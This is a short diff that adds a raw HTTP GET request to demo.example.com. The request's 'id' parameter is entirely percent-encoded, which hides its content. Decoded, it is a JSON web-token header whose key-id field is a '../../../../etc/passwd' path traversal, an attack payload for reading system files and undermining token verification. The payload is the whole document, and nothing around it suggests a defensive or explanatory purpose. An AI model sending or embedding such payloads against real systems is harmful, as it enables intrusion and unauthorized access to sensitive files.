@@ -1,0 +1,4 @@
+GET /a?id=%7B%22%6B%69%64%22%3A%22%2E%2E%2F%2E%2E%2F%2E%2E%2F%2E%2E%2F%65%74%63%2F%70%61%73%73%77%64%22%2C%22%61%6C%67%22%3A%22%52%53%32%35%36%22%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
